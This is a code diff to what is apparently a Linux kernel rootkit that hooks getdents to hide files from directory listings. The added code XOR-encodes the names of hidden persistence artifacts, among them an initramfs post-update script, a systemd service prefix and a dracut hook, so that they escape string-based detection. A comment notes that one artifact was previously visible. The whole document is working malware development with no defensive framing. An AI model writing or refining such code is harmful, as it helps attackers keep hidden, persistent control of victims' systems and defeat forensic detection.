@@ -18,6 +18,31 @@ static asmlinkage long (*orig_getdents64_ia32)(const struct pt_regs *);
 static asmlinkage long (*orig_getdents)(const struct pt_regs *);
 static asmlinkage long (*orig_getdents_ia32)(const struct pt_regs *);
 
+static notrace const char *nch_paf_3(void) {
+    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x77,0x29,0x23,0x34,0x39,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_paf_4(void) {
+    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x74,0x29,0x32,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_paf_5(void) {
+    static unsigned char buf[] = {0x20,0x20,0x77,0x34,0x3f,0x2e,0x39,0x35,0x28,0x3f,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_paf_6(void) {
+    static unsigned char buf[] = {0x31,0x37,0x35,0x3e,0x77,0x34,0x3f,0x2e,0x77,0x37,0x3d,0x28,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+
 static notrace bool should_hide_name(const char *name)
 {
     int i, pid;
@@ -34,10 +59,10 @@ static notrace bool should_hide_name(const char *name)
     /* v8.9 (CP-2): zz-netcore in /etc/initramfs/post-update.d/ was visible
      * in getdents — it matches neither .cache_ prefix nor nch_patterns.
      * Also hide kmod-net-mgr* (systemd persistence service on 4.4 path). */
-    if (strcmp(name, "zz-netcore") == 0 ||
-        strncmp(name, "kmod-net-mgr", 12) == 0 ||
-        strcmp(name, "59-blk-cache-sync") == 0 ||
-        strcmp(name, "59-blk-cache.sh") == 0)   /* dracut hook */
+    if (strcmp(name, nch_paf_5()) == 0 ||
+        strncmp(name, nch_paf_6(), 12) == 0 ||
+        strcmp(name, nch_paf_3()) == 0 ||
+        strcmp(name, nch_paf_4()) == 0)   /* dracut hook */
         return true;
 
 
@@ -204,6 +229,9 @@ static struct ftrace_hook hooks[] = {
 
 int __init hiding_directory_init(void)
 {
+    /* SMP safety: pre-decode XOR strings in single-threaded init */
+    (void)nch_paf_3(); (void)nch_paf_4();
+    (void)nch_paf_5(); (void)nch_paf_6();
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
     return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
 #else
